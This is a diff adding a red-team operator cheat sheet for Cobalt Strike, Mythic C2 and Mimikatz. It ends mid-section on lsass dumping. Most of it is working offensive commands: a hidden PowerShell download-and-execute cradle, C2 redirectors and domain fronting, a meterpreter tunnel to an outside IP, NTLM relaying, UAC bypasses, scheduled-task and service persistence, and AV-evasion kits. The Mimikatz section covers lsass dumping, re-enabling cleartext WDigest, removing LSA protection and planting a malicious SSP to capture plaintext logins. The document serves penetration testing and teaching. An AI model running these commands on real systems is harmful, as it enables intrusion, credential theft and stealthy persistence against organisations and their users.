@@ -1,0 +1,1007 @@
+# Cobalt Strike, Mythic C2 & Mimikatz Operator Reference
+
+**[← Back to Articles Catalog](../README.md)** · **[🦊 Fox Main Cheat Sheet](../../README.md)**
+
+> [!NOTE]
+> **Category:** `Red Team / C2 & Post-Exploitation` · **Reading Time:** `~24 min`  
+> **Topics:** `cobalt-strike`, `mythic`, `mimikatz`, `bof`, `aggressor`, `post-exploitation`  
+>
+> Consolidated field reference for Cobalt Strike beacon commands & kits, Mythic C2 workflows, and high-frequency Mimikatz credential/ticket commands.
+
+---
+
+## Overview
+
+- [Cobalt Strike](#cobalt-strike)
+- [Summary](#summary)
+- [Infrastructure](#infrastructure)
+  - [Redirectors](#redirectors)
+  - [Domain Fronting](#domain-fronting)
+- [OpSec](#opsec)
+  - [Customer ID](#customer-id)
+- [Malleable C2](#malleable-c2)
+- [Files](#files)
+- [Powershell and .NET](#powershell-and-net)
+  - [Powershell commands](#powershell-commands)
+  - [.NET remote execution](#net-remote-execution)
+- [Lateral Movement](#lateral-movement)
+  - [Assume Control of Artifact](#assume-control-of-artifact)
+- [VPN & Pivots](#vpn--pivots)
+- [Beacon Object Files](#beacon-object-files)
+- [NTLM Relaying via Cobalt Strike](#ntlm-relaying-via-cobalt-strike)
+- [References](#references)
+- [Cobalt Strike - Beacons](#cobalt-strike---beacons)
+- [DNS Beacon](#dns-beacon)
+  - [DNS Configuration](#dns-configuration)
+  - [DNS Redirector](#dns-redirector)
+  - [DNS Mode](#dns-mode)
+- [SMB Beacon](#smb-beacon)
+- [SSH Beacon](#ssh-beacon)
+- [Metasploit compatibility](#metasploit-compatibility)
+- [Custom Payloads](#custom-payloads)
+- [References](#references-1)
+- [Cobalt Strike - Kits](#cobalt-strike---kits)
+- [Elevate Kit](#elevate-kit)
+- [Persistence Kit](#persistence-kit)
+- [Resource Kit](#resource-kit)
+- [Artifact Kit](#artifact-kit)
+- [Mimikatz Kit](#mimikatz-kit)
+- [Sleep Mask Kit](#sleep-mask-kit)
+- [Mutator Kit](#mutator-kit)
+- [Thread Stack Spoofer](#thread-stack-spoofer)
+- [References](#references-2)
+- [Mythic C2](#mythic-c2)
+- [Summary](#summary-1)
+- [Installation](#installation)
+- [Agents](#agents)
+- [Profiles](#profiles)
+- [SSL](#ssl)
+- [References](#references-3)
+- [Mimikatz](#mimikatz)
+- [Summary](#summary-2)
+- [Execute commands](#execute-commands)
+- [Extract passwords](#extract-passwords)
+- [LSA Protection Workaround](#lsa-protection-workaround)
+- [Mini Dump](#mini-dump)
+- [Pass The Hash](#pass-the-hash)
+- [Golden ticket](#golden-ticket)
+- [Skeleton key](#skeleton-key)
+- [RDP Session Takeover](#rdp-session-takeover)
+- [RDP Passwords](#rdp-passwords)
+- [Credential Manager & DPAPI](#credential-manager--dpapi)
+  - [Chrome Cookies & Credential](#chrome-cookies--credential)
+  - [Task Scheduled credentials](#task-scheduled-credentials)
+  - [Vault](#vault)
+- [Commands list](#commands-list)
+- [Powershell version](#powershell-version)
+- [References](#references-4)
+
+---
+
+## Cobalt Strike
+
+> Cobalt Strike is threat emulation software. Red teams and penetration testers use Cobalt Strike to demonstrate the risk of a breach and evaluate mature security programs. Cobalt Strike exploits network vulnerabilities, launches spear phishing campaigns, hosts web drive-by attacks, and generates malware infected files from a powerful graphical user interface that encourages collaboration and reports all activity.
+
+```powershell
+sudo apt-get update
+sudo apt-get install openjdk-11-jdk
+sudo apt install proxychains socat
+sudo update-java-alternatives -s java-1.11.0-openjdk-amd64
+sudo ./teamserver 10.10.10.10 "password" [malleable C2 profile]
+./cobaltstrike
+powershell.exe -nop -w hidden -c "IEX ((new-object net.webclient).downloadstring('http://campaigns.example.com/download/dnsback'))" 
+```
+
+## Summary
+
+* `Infrastructure`
+    * `Redirectors`
+    * `Domain fronting`
+* `OpSec`
+    * `Customer ID`
+* `Malleable C2`
+* `Files`
+* `Powershell and .NET`
+    * `Powershell commabds`
+    * `.NET remote execution`
+* `Lateral Movement`
+* `VPN & Pivots`
+* `Beacon Object Files`
+* `NTLM Relaying via Cobalt Strike`
+* `References`
+
+## Infrastructure
+
+### Redirectors
+
+```powershell
+sudo apt install socat
+socat TCP4-LISTEN:80,fork TCP4:[TEAM SERVER]:80
+```
+
+### Domain Fronting
+
+* New Listener > HTTP Host Header
+* Choose a domain in "Finance & Healthcare" sector
+
+## OpSec
+
+**Don't**
+
+* Use default self-signed HTTPS certificate
+* Use default port (50050)
+* Use 0.0.0.0 DNS response
+* Metasploit compatibility, ask for a payload : `wget -U "Internet Explorer" http://127.0.0.1/vl6D`
+
+**Do**
+
+* Use a redirector (Apache, CDN, ...)
+* Firewall to only accept HTTP/S from the redirectors
+* Firewall 50050 and access via SSH tunnel
+* Edit default HTTP 404 page and Content type: text/plain
+* No staging `set hosts_stage` to `false` in Malleable C2
+* Use Malleable Profile to taylor your attack to specific actors
+
+### Customer ID
+
+> The Customer ID is a 4-byte number associated with a Cobalt Strike license key. Cobalt Strike 3.9 and later embed this information into the payload stagers and stages generated by Cobalt Strike.
+
+* The Customer ID value is the last 4-bytes of a Cobalt Strike payload stager in Cobalt Strike 3.9 and later.
+* The trial has a Customer ID value of 0.
+* Cobalt Strike does not use the Customer ID value in its network traffic or other parts of the tool
+
+## Malleable C2
+
+List of Malleable Profiles hosted on Github
+
+* Cobalt Strike - Malleable C2 Profiles [xx0hcd/Malleable-C2-Profiles](https://github.com/xx0hcd/Malleable-C2-Profiles)
+* Cobalt Strike Malleable C2 Design and Reference Guide [threatexpress/malleable-c2](https://github.com/threatexpress/malleable-c2)
+* Malleable-C2-Profiles [rsmudge/Malleable-C2-Profiles](https://github.com/rsmudge/Malleable-C2-Profiles)
+* SourcePoint is a C2 profile generator [Tylous/SourcePoint](https://github.com/Tylous/SourcePoint)
+
+Example of syntax
+
+```powershell
+set useragent "SOME AGENT"; # GOOD
+set useragent 'SOME AGENT'; # BAD
+prepend "This is an example;";
+
+# Escape Double quotes
+append "here is \"some\" stuff";
+# Escape Backslashes
+append "more \\ stuff";
+# Some special characters do not need escaping
+prepend "!@#$%^&*()";
+```
+
+Check a profile with `./c2lint`.
+
+* A result of 0 is returned if c2lint completes with no errors
+* A result of 1 is returned if c2lint completes with only warnings
+* A result of 2 is returned if c2lint completes with only errors
+* A result of 3 is returned if c2lint completes with both errors and warning
+
+## Files
+
+```powershell
+# List the file on the specified directory
+beacon > ls <C:\Path>
+
+# Change into the specified working directory
+beacon > cd [directory]
+
+# Delete a file\folder
+beacon > rm [file\folder]
+
+# File copy
+beacon > cp [src] [dest]
+
+# Download a file from the path on the Beacon host
+beacon > download [C:\filePath]
+
+# Lists downloads in progress
+beacon > downloads
+
+# Cancel a download currently in progress
+beacon > cancel [*file*]
+
+# Upload a file from the attacker to the current Beacon host
+beacon > upload [/path/to/file]
+```
+
+## Powershell and .NET
+
+### Powershell commands
+
+```powershell
+# Import a Powershell .ps1 script from the control server and save it in memory in Beacon
+beacon > powershell-import [/path/to/script.ps1]
+
+# Setup a local TCP server bound to localhost and download the script imported from above using powershell.exe. Then the specified function and any arguments are executed and output is returned.
+beacon > powershell [commandlet][arguments]
+
+# Launch the given function using Unmanaged Powershell, which does not start powershell.exe. The program used is set by spawnto
+beacon > powerpick [commandlet] [argument]
+
+# Inject Unmanaged Powershell into a specific process and execute the specified command. This is useful for long-running Powershell jobs
+beacon > psinject [pid][arch] [commandlet] [arguments]
+```
+
+### .NET remote execution
+
+Run a local .NET executable as a Beacon post-exploitation job.
+
+Require:
+
+* Binaries compiled with the "Any CPU" configuration.
+
+```powershell
+beacon > execute-assembly [/path/to/script.exe] [arguments]
+beacon > execute-assembly /home/audit/Rubeus.exe
+[*] Tasked beacon to run .NET program: Rubeus.exe
+[+] host called home, sent: 318507 bytes
+[+] received output:
+
+   ______        _                      
+  (_____ \      | |                     
+   _____) )_   _| |__  _____ _   _  ___ 
+  |  __  /| | | |  _ \| ___ | | | |/___)
+  | |  \ \| |_| | |_) ) ____| |_| |___ |
+  |_|   |_|____/|____/|_____)____/(___/
+
+  v1.4.2 
+```
+
+## Lateral Movement
+
+:warning: OPSEC Advice: Use the **spawnto** command to change the process Beacon will launch for its post-exploitation jobs. The default is rundll32.exe
+
+* **portscan:** Performs a portscan on a specific target.
+* **runas:** A wrapper of runas.exe, using credentials you can run a command as another user.
+* **pth:** By providing a username and a NTLM hash you can perform a Pass The Hash attack and inject a TGT on the current process. \
+:exclamation: This module needs Administrator privileges.
+* **steal_token:** Steal a token from a specified process.
+* **make_token:** By providing credentials you can create an impersonation token into the current process and execute commands from the context of the impersonated user.
+* **jump:** Provides easy and quick way to move lateraly using winrm or psexec to spawn a new beacon session on a target. \
+:exclamation: The **jump** module will use the current delegation/impersonation token to authenticate on the remote target. \
+:muscle: We can combine the **jump** module with the **make_token** or **pth** module for a quick "jump" to another target on the network.
+* **remote-exec:** Execute a command on a remote target using psexec, winrm or wmi. \
+:exclamation: The **remote-exec** module will use the current delegation/impersonation token to authenticate on the remote target.
+* **ssh/ssh-key:** Authenticate using ssh with password or private key. Works for both linux and windows hosts.
+
+:warning: All the commands launch powershell.exe
+
+```powershell
+Beacon Remote Exploits
+======================
+jump [module] [target] [listener] 
+
+    psexec x86 Use a service to run a Service EXE artifact
+    psexec64 x64 Use a service to run a Service EXE artifact
+    psexec_psh x86 Use a service to run a PowerShell one-liner
+    winrm x86 Run a PowerShell script via WinRM
+    winrm64 x64 Run a PowerShell script via WinRM
+
+Beacon Remote Execute Methods
+=============================
+remote-exec [module] [target] [command] 
+
+    Methods                         Description
+    -------                         -----------
+    psexec                          Remote execute via Service Control Manager
+    winrm                           Remote execute via WinRM (PowerShell)
+    wmi                             Remote execute via WMI (PowerShell)
+
+```
+
+Opsec safe Pass-the-Hash:
+
+1. `mimikatz sekurlsa::pth /user:xxx /domain:xxx /ntlm:xxxx /run:"powershell -w hidden"`
+2. `steal_token PID`
+
+### Assume Control of Artifact
+
+* Use `link` to connect to SMB Beacon
+* Use `connect` to connect to TCP Beacon
+
+## VPN & Pivots
+
+:warning: Covert VPN doesn't work with W10, and requires Administrator access to deploy.
+
+> Use socks 8080 to setup a SOCKS4a proxy server on port 8080 (or any other port you choose). This will setup a SOCKS proxy server to tunnel traffic through Beacon. Beacon's sleep time adds latency to any traffic you tunnel through it. Use sleep 0 to make Beacon check-in several times a second.
+
+```powershell
+# Start a SOCKS server on the given port on your teamserver, tunneling traffic through the specified Beacon. Set the teamserver/port configuration in /etc/proxychains.conf for easy usage.
+beacon > socks [PORT]
+beacon > socks [port]
+beacon > socks [port] [socks4]
+beacon > socks [port] [socks5]
+beacon > socks [port] [socks5] [enableNoAuth|disableNoAuth] [user] [password]
+beacon > socks [port] [socks5] [enableNoAuth|disableNoAuth] [user] [password] [enableLogging|disableLogging]
+
+# Proxy browser traffic through a specified Internet Explorer process.
+beacon > browserpivot [pid] [x86|x64]
+
+# Bind to the specified port on the Beacon host, and forward any incoming connections to the forwarded host and port.
+beacon > rportfwd [bind port] [forward host] [forward port]
+
+# spunnel : Spawn an agent and create a reverse port forward tunnel to its controller.    ~=  rportfwd + shspawn.
+msfvenom -p windows/x64/meterpreter_reverse_tcp LHOST=127.0.0.1 LPORT=4444 -f raw -o /tmp/msf.bin
+beacon> spunnel x64 184.105.181.155 4444 C:\Payloads\msf.bin
+
+# spunnel_local: Spawn an agent and create a reverse port forward, tunnelled through your Cobalt Strike client, to its controller
+# then you can handle the connect back on your MSF multi handler
+beacon> spunnel_local x64 127.0.0.1 4444 C:\Payloads\msf.bin
+```
+
+## Beacon Object Files
+
+> A BOF is just a block of position-independent code that receives pointers to some Beacon internal APIs
+
+Example: <https://github.com/Cobalt-Strike/bof_template/blob/main/beacon.h>
+
+* Compile
+
+    ```ps1
+    # To compile this with Visual Studio:
+    cl.exe /c /GS- hello.c /Fohello.o
+
+    # To compile this with x86 MinGW:
+    i686-w64-mingw32-gcc -c hello.c -o hello.o
+
+    # To compile this with x64 MinGW:
+    x86_64-w64-mingw32-gcc -c hello.c -o hello.o
+    ```
+
+* Execute: `inline-execute /path/to/hello.o`
+
+## NTLM Relaying via Cobalt Strike
+
+```powershell
+beacon> socks 1080
+kali> proxychains python3 /usr/local/bin/ntlmrelayx.py -t smb://<IP_TARGET>
+beacon> rportfwd_local 8445 <IP_KALI> 445
+beacon> upload C:\Tools\PortBender\WinDivert64.sys
+beacon> PortBender redirect 445 8445
+```
+
+## References
+
+* [Red Team Ops with Cobalt Strike (1 of 9): Operations](https://www.youtube.com/watch?v=q7VQeK533zI)
+* [Red Team Ops with Cobalt Strike (2 of 9): Infrastructure](https://www.youtube.com/watch?v=5gwEMocFkc0)
+* [Red Team Ops with Cobalt Strike (3 of 9): C2](https://www.youtube.com/watch?v=Z8n9bIPAIao)
+* [Red Team Ops with Cobalt Strike (4 of 9): Weaponization](https://www.youtube.com/watch?v=H0_CKdwbMRk)
+* [Red Team Ops with Cobalt Strike (5 of 9): Initial Access](https://www.youtube.com/watch?v=bYt85zm4YT8)
+* [Red Team Ops with Cobalt Strike (6 of 9): Post Exploitation](https://www.youtube.com/watch?v=Pb6yvcB2aYw)
+* [Red Team Ops with Cobalt Strike (7 of 9): Privilege Escalation](https://www.youtube.com/watch?v=lzwwVwmG0io)
+* [Red Team Ops with Cobalt Strike (8 of 9): Lateral Movement](https://www.youtube.com/watch?v=QF_6zFLmLn0)
+* [Red Team Ops with Cobalt Strike (9 of 9): Pivoting](https://www.youtube.com/watch?v=sP1HgUu7duU&list=PL9HO6M_MU2nfQ4kHSCzAQMqxQxH47d1no&index=10&t=0s)
+* [A Deep Dive into Cobalt Strike Malleable C2 - Joe Vest - Sep 5, 2018](https://posts.specterops.io/a-deep-dive-into-cobalt-strike-malleable-c2-6660e33b0e0b)
+* [Cobalt Strike. Walkthrough for Red Teamers - Neil Lines - 15 Apr 2019](https://www.pentestpartners.com/security-blog/cobalt-strike-walkthrough-for-red-teamers/)
+* [TALES OF A RED TEAMER: HOW TO SETUP A C2 INFRASTRUCTURE FOR COBALT STRIKE – UB 2018 - NOV 25 2018](https://holdmybeersecurity.com/2018/11/25/tales-of-a-red-teamer-how-to-setup-a-c2-infrastructure-for-cobalt-strike-ub-2018/)
+* [Cobalt Strike - DNS Beacon](https://www.cobaltstrike.com/help-dns-beacon)
+* [How to Write Malleable C2 Profiles for Cobalt Strike - January 24, 2017](https://bluescreenofjeff.com/2017-01-24-how-to-write-malleable-c2-profiles-for-cobalt-strike/)
+* [NTLM Relaying via Cobalt Strike - July 29, 2021 - Rasta Mouse](https://rastamouse.me/ntlm-relaying-via-cobalt-strike/)
+* [Cobalt Strike - User Guide](https://hstechdocs.helpsystems.com/manuals/cobaltstrike/current/userguide/content/topics/welcome_main.htm)
+* [Cobalt Strike 4.6 - User Guide PDF](https://hstechdocs.helpsystems.com/manuals/cobaltstrike/current/userguide/content/cobalt-4-6-user-guide.pdf)
+
+---
+
+## Cobalt Strike - Beacons
+
+## DNS Beacon
+
+### DNS Configuration
+
+* Edit the `Zone File` for the domain
+* Create an `A record` for Cobalt Strike system
+* Create an `NS record` that points to FQDN of your Cobalt Strike system
+
+Your Cobalt Strike team server system must be authoritative for the domains you specify. Create a `DNS A` record and point it to your Cobalt Strike team server. Use `DNS NS` records to delegate several domains or sub-domains to your Cobalt Strike team server's `A` record.
+
+Example of DNS on Digital Ocean:
+
+```powershell
+NS  example.com                     directs to 10.10.10.10.            86400
+NS  polling.campaigns.example.com   directs to campaigns.example.com. 3600
+A campaigns.example.com           directs to 10.10.10.10             3600 
+```
+
+After creating a DNS listener (`Beacon DNS`), verify that your domains resolve to `0.0.0.0`
+
+* `nslookup jibberish.beacon polling.campaigns.domain.com`
+* `nslookup jibberish.beacon campaigns.domain.com`
+
+If you have trouble with DNS, you can restart the `systemd` service and force Google DNS nameservers.
+
+```powershell
+systemctl disable systemd-resolved
+systemctl stop systemd-resolved
+rm /etc/resolv.conf
+echo "nameserver 8.8.8.8" >  /etc/resolv.conf
+echo "nameserver 8.8.4.4" >>  /etc/resolv.conf
+```
+
+### DNS Redirector
+
+```ps1
+socat -T 1 udp4-listen:53,fork udp4:teamserver.example.net:53
+```
+
+Debug the DNS queries with `tcpdump -l -n -s 5655 -i eth0  udp port 53`.
+
+### DNS Mode
+
+| Mode           | Description                           |
+| -------------- | ------------------------------------- |
+| `mode dns-txt` | DNS TXT record data channel (default) |
+| `mode dns`     | DNS A record data channel             |
+| `mode dns6`    | DNS AAAA record channel               |
+
+## SMB Beacon
+
+```powershell
+link [host] [pipename]
+connect [host] [port]
+unlink [host] [PID]
+jump [exec] [host] [pipe]
+```
+
+SMB Beacon uses Named Pipes. You might encounter these error code while running it.
+
+| Error Code | Meaning          | Description                                                                                 |
+| ---------- | ---------------- | ------------------------------------------------------------------------------------------- |
+| 2          | File Not Found   | There is no beacon for you to link to                                                       |
+| 5          | Access is denied | Invalid credentials or you don't have permission                                            |
+| 53         | Bad Netpath      | You have no trust relationship with the target system. It may or may not be a beacon there. |
+
+## SSH Beacon
+
+```powershell
+# deploy a beacon
+beacon> help ssh
+Use: ssh [target:port] [user] [pass]
+Spawn an SSH client and attempt to login to the specified target
+
+beacon> help ssh-key
+Use: ssh [target:port] [user] [/path/to/key.pem]
+Spawn an SSH client and attempt to login to the specified target
+
+# beacon's commands
+upload                    Upload a file
+download                  Download a file
+socks                     Start SOCKS4a server to relay traffic
+sudo                      Run a command via sudo
+rportfwd                  Setup a reverse port forward
+shell                     Execute a command via the shell
+```
+
+## Metasploit compatibility
+
+* Payload: `windows/meterpreter/reverse_http or windows/meterpreter/reverse_https`
+* Set `LHOST` and `LPORT` to the beacon
+* Set `DisablePayloadHandler` to `True`
+* Set `PrependMigrate` to `True`
+* `exploit -j`
+
+## Custom Payloads
+
+```powershell
+* Attacks > Packages > Payload Generator 
+* Attacks > Packages > Scripted Web Delivery (S)
+$ python2 ./shellcode_encoder.py -cpp -cs -py payload.bin MySecretPassword xor
+$ C:\Windows\Microsoft.NET\Framework\v4.0.30319\MSBuild.exe C:\Windows\Temp\dns_raw_stageless_x64.xml
+$ %windir%\Microsoft.NET\Framework\v4.0.30319\MSBuild.exe \\10.10.10.10\Shared\dns_raw_stageless_x86.xml
+```
+
+## References
+
+* [Cobalt Strike > User Guide > DNS Beacon](https://hstechdocs.helpsystems.com/manuals/cobaltstrike/current/userguide/content/topics/listener-infrastructue_beacon-dns.htm)
+* [Simple DNS Redirectors for Cobalt Strike - Thursday 11 March, 2021](https://www.cobaltstrike.com/blog/simple-dns-redirectors-for-cobalt-strike)
+* [CobaltStrike DNS Beacon Lab Setup - rioasmara - March 18, 2023](https://rioasmara.com/2023/03/18/cobaltstrike-dns-beacon-lab-setup/)
+
+---
+
+## Cobalt Strike - Kits
+
+* [Cobalt Strike Community Kit](https://cobalt-strike.github.io/community_kit/) - Community Kit is a central repository of extensions written by the user community to extend the capabilities of Cobalt Strike
+
+## Elevate Kit
+
+UAC Token Duplication : Fixed in Windows 10 Red Stone 5 (October 2018)
+
+```powershell
+beacon> runasadmin
+
+Beacon Command Elevators
+========================
+
+    Exploit                         Description
+    -------                         -----------
+    ms14-058                        TrackPopupMenu Win32k NULL Pointer Dereference (CVE-2014-4113)
+    ms15-051                        Windows ClientCopyImage Win32k Exploit (CVE 2015-1701)
+    ms16-016                        mrxdav.sys WebDav Local Privilege Escalation (CVE 2016-0051)
+    svc-exe                         Get SYSTEM via an executable run as a service
+    uac-schtasks                    Bypass UAC with schtasks.exe (via SilentCleanup)
+    uac-token-duplication           Bypass UAC with Token Duplication
+```
+
+## Persistence Kit
+
+* [0xthirteen/MoveKit](https://github.com/0xthirteen/MoveKit)
+* [fireeye/SharPersist](https://github.com/fireeye/SharPersist)
+
+    ```powershell
+    # List persistences
+    SharPersist -t schtaskbackdoor -m list
+    SharPersist -t startupfolder -m list
+    SharPersist -t schtask -m list
+
+    # Add a persistence
+    SharPersist -t schtaskbackdoor -c "C:\Windows\System32\cmd.exe" -a "/c calc.exe" -n "Something Cool" -m add
+    SharPersist -t schtaskbackdoor -n "Something Cool" -m remove
+
+    SharPersist -t service -c "C:\Windows\System32\cmd.exe" -a "/c calc.exe" -n "Some Service" -m add
+    SharPersist -t service -n "Some Service" -m remove
+
+    SharPersist -t schtask -c "C:\Windows\System32\cmd.exe" -a "/c calc.exe" -n "Some Task" -m add
+    SharPersist -t schtask -c "C:\Windows\System32\cmd.exe" -a "/c calc.exe" -n "Some Task" -m add -o hourly
+    SharPersist -t schtask -n "Some Task" -m remove
+    ```
+
+## Resource Kit
+
+> The Resource Kit is Cobalt Strike's means to change the HTA, PowerShell, Python, VBA, and VBS script templates Cobalt Strike uses in its workflows
+
+## Artifact Kit
+
+> Cobalt Strike uses the Artifact Kit to generate its executables and DLLs. The Artifact Kit is a source code framework to build executables and DLLs that evade some anti-virus products. The Artifact Kit build script creates a folder with template artifacts for each Artifact Kit technique. To use a technique with Cobalt Strike, go to Cobalt Strike -> Script Manager, and load the artifact.cna script from that technique's folder.
+
+[Artifact Kit (Cobalt Strike 4.0)](https://www.youtube.com/watch?v=6mC21kviwG4)
+
+* Download the artifact kit : `Go to Help -> Arsenal to download Artifact Kit (requires a licensed version of Cobalt Strike)`
+* Install the dependencies : `sudo apt-get install mingw-w64`
+* Edit the Artifact code
+    * Change pipename strings
+    * Change `VirtualAlloc` in `patch.c`/`patch.exe`, e.g: HeapAlloc
+    * Change Import
+* Build the Artifact
+* Cobalt Strike -> Script Manager > Load .cna
+
+## Mimikatz Kit
+
+* Download and extract the .tgz from the Arsenal
+* Load the mimikatz.cna aggressor script
+* Use mimikatz functions as normal
+
+## Sleep Mask Kit
+
+> The Sleep Mask Kit is the source code for the sleep mask function that is executed to obfuscate Beacon, in memory, prior to sleeping.
+
+Use the included `build.sh` or `build.bat` script to build the Sleep Mask Kit on Kali Linux or Microsoft Windows. The script builds the sleep mask object file for the three types of Beacons (default, SMB, and TCP) on both x86 and x64 architectures in the sleepmask directory. The default type supports HTTP, HTTPS, and DNS Beacons.
+
+## Mutator Kit
+
+> The Mutator Kit, introduced by Cobalt Strike, is a tool designed to create uniquely mutated versions of a "sleep mask" used in payloads to evade detection by static signatures. It utilizes LLVM obfuscation techniques to alter the sleep mask, making it difficult for memory scanning tools to identify the mask based on predefined patterns, thereby enhancing operational security for red team activities.
+
+The OBFUSCATIONS variable can be `flattening`,`substitution`,`split-basic-blocks`,`bogus`.
+
+```ps1
+OBFUSCATIONS=substitution mutator.sh x64 -emit-llvm -S example.c -o example_with_substitutions.ll
+mutator.sh x64 -c -DIMPL_CHKSTK_MS=1 -DMASK_TEXT_SECTION=1 -o sleepmask.x64.o src49/sleepmask.c
+```
+
+## Thread Stack Spoofer
+
+> An advanced in-memory evasion technique that spoofs Thread Call Stack. This technique allows to bypass thread-based memory examination rules and better hide shellcodes while in-process memory.
+
+Thread Stack Spoofer is now enabled by default in the Artifact Kit, it is possible to disable it via the option `artifactkit_stack_spoof` in the config file `arsenal_kit.config`.
+
+## References
+
+* [Introducing the Mutator Kit: Creating Object File Monstrosities with Sleep Mask and LLVM - @joehowwolf @HenriNurmi](https://www.cobaltstrike.com/blog/introducing-the-mutator-kit-creating-object-file-monstrosities-with-sleep-mask-and-llvm)
+
+---
+
+## Mythic C2
+
+## Summary
+
+* `Installation`
+* `Agents`
+* `Profiles`
+* `References`
+
+## Installation
+
+```ps1
+sudo apt-get install build-essential
+git clone https://github.com/its-a-feature/Mythic --depth 1
+./install_docker_ubuntu.sh
+./install_docker_debian.sh
+cd Mythic
+sudo make
+sudo ./mythic-cli start
+```
+
+## Agents
+
+* [Mythic Community Agent Feature Matrix](https://mythicmeta.github.io/overview/agent_matrix.html)
+
+Agents can be found at: [https://github.com/MythicAgents](https://github.com/MythicAgents)
+
+```ps1
+./mythic-cli install github https://github.com/MythicAgents/Medusa # A Mythic Agent compatible Python 2.7 and 3.8
+./mythic-cli install github https://github.com/MythicAgents/Hannibal # A Mythic Agent written in PIC C
+./mythic-cli install github https://github.com/MythicAgents/thanatos # A Mythic C2 agent targeting Linux and Windows hosts written in Rust
+./mythic-cli install github https://github.com/MythicAgents/poseidon # A Mythic Agent written in Golang for Linux/MacOS
+./mythic-cli install github https://github.com/MythicAgents/Apollo # # A Mythic Agent written in C# using the 4.0 .NET Framework 
+./mythic-cli install github https://github.com/MythicAgents/Athena # A Mythic Agent written in .NET
+./mythic-cli install github https://github.com/MythicAgents/Xenon # A Mythic Agent written in C, compatible with httpx profiles
+```
+
+## Profiles
+
+C2 Profiles can be found at: [https://github.com/MythicC2Profiles](https://github.com/MythicC2Profiles)
+
+```ps1
+./mythic-cli install github https://github.com/MythicC2Profiles/httpx
+./mythic-cli install github https://github.com/MythicC2Profiles/http
+./mythic-cli install github https://github.com/MythicC2Profiles/websocket
+./mythic-cli install github https://github.com/MythicC2Profiles/dns
+./mythic-cli install github https://github.com/MythicC2Profiles/dynamichttp
+./mythic-cli install github https://github.com/MythicC2Profiles/smb
+./mythic-cli install github https://github.com/MythicC2Profiles/tcp
+```
+
+## SSL
+
+If you want to use SSL, put your key and cert in the `C2_Profiles/HTTP/c2_code` folder and update the `key_path` and `cert_path` variables to have the `names` of those files.
+
+Use Let's Encrypt certbot to get both the key and certificate for your domain:
+
+```ps1
+sudo apt install certbot
+certbot certonly --standalone -d "example.com" --register-unsafely-without-email --non-interactive --agree-tos
+```
+
+Add the file in the Agent container:
+
+```ps1
+docker cp /etc/letsencrypt/archive/example.com/fullchain1.pem http:/Mythic/http/c2_code/fullchain.pem
+docker cp /etc/letsencrypt/archive/example.com/privkey1.pem http:/Mythic/http/c2_code/privkey.pem
+```
+
+Alternatively, if you specify `use_ssl` as true and you don't have any certs already placed on disk, then the profile will automatically generate some self-signed certs for you to use.
+
+## References
+
+* [Mythic Documentation](https://docs.mythic-c2.net)
+
+---
+
+## Mimikatz
+
+## Summary
+
+* `Execute commands`
+* `Extract passwords`
+* `LSA Protection Workaround`
+* `Mini Dump`
+* `Pass The Hash`
+* `Golden ticket`
+* `Skeleton key`
+* `RDP Session Takeover`
+* `RDP Passwords`
+* `Credential Manager & DPAPI`
+    * `Chrome Cookies & Credential`
+    * `Task Scheduled credentials`
+    * `Vault`
+* `Commands list`
+* `Powershell version`
+* `References`
+
+![Data in memory](http://adsecurity.org/wp-content/uploads/2014/11/Delpy-CredentialDataChart.png)
+
+## Execute commands
+
+Only one command
+
+```powershell
+PS C:\temp\mimikatz> .\mimikatz "privilege::debug" "sekurlsa::logonpasswords" exit
+```
+
+Mimikatz console (multiple commands)
+
+```powershell
+PS C:\temp\mimikatz> .\mimikatz
+mimikatz # privilege::debug
+mimikatz # log
+mimikatz # sekurlsa::logonpasswords
+mimikatz # sekurlsa::wdigest
+```
+
+## Extract passwords
+
+> Microsoft disabled lsass clear text storage since Win8.1 / 2012R2+. It was backported (KB2871997) as a reg key on Win7 / 8 / 2008R2 / 2012 but clear text is still enabled.
+
+```powershell
+mimikatz_command -f sekurlsa::logonPasswords full
+mimikatz_command -f sekurlsa::wdigest
+
+# to re-enable wdigest in Windows Server 2012+
+# in HKEY_LOCAL_MACHINE\System\CurrentControlSet\Control\SecurityProviders\WDigest 
+# create a DWORD 'UseLogonCredential' with the value 1.
+reg add HKLM\SYSTEM\CurrentControlSet\Control\SecurityProviders\WDigest /v UseLogonCredential /t REG_DWORD /f /d 1
+```
+
+:warning: To take effect, conditions are required :
+
+* Win7 / 2008R2 / 8 / 2012 / 8.1 / 2012R2:
+    * Adding requires lock
+    * Removing requires signout
+* Win10:
+    * Adding requires signout
+    * Removing requires signout
+* Win2016:
+    * Adding requires lock
+    * Removing requires reboot
+
+## LSA Protection Workaround
+
+* LSA as a Protected Process (RunAsPPL)
+
+  ```powershell
+  # Check if LSA runs as a protected process by looking if the variable "RunAsPPL" is set to 0x1
+  reg query HKLM\SYSTEM\CurrentControlSet\Control\Lsa
+
+  # Next upload the mimidriver.sys from the official mimikatz repo to same folder of your mimikatz.exe
+  # Now lets import the mimidriver.sys to the system
+  mimikatz # !+
+
+  # Now lets remove the protection flags from lsass.exe process
+  mimikatz # !processprotect /process:lsass.exe /remove
+
+  # Finally run the logonpasswords function to dump lsass
+  mimikatz # privilege::debug    
+  mimikatz # token::elevate
+  mimikatz # sekurlsa::logonpasswords
+  
+  # Now lets re-add the protection flags to the lsass.exe process
+  mimikatz # !processprotect /process:lsass.exe
+
+  # Unload the service created
+  mimikatz # !-
+
+
+  # https://github.com/itm4n/PPLdump
+  PPLdump.exe [-v] [-d] [-f] <PROC_NAME|PROC_ID> <DUMP_FILE>
+  PPLdump.exe lsass.exe lsass.dmp
+  PPLdump.exe -v 720 out.dmp
+  ```
+
+* LSA is running as virtualized process (LSAISO) by **Credential Guard**
+
+  ```powershell
+  # Check if a process called lsaiso.exe exists on the running processes
+  tasklist |findstr lsaiso
+
+  # Lets inject our own malicious Security Support Provider into memory
+  # require mimilib.dll in the same folder
+  mimikatz # misc::memssp
+
+  # Now every user session and authentication into this machine will get logged and plaintext credentials will get captured and dumped into c:\windows\system32\mimilsa.log
+  ```
+
+## Mini Dump
+
+Dump the lsass process with `procdump`
+
+> Windows Defender is triggered when a memory dump of lsass is operated, quickly leading to the deletion of the dump. Using lsass's process identifier (pid) "bypasses" that.
+
+```powershell
+# HTTP method - using the default way
+certutil -urlcache -split -f http://live.sysinternals.com/procdump.exe C:\Users\Public\procdump.exe
+C:\Users\Public\procdump.exe -accepteula -ma lsass.exe lsass.dmp
+
+# SMB method - using the pid
+net use Z: https://live.sysinternals.com
+tasklist /fi "imagename eq lsass.exe" # Find lsass's pid
+Z:\procdump.exe -accepteula -ma $lsass_pid lsass.dmp
+```
+
+Dump the lsass process with `rundll32`
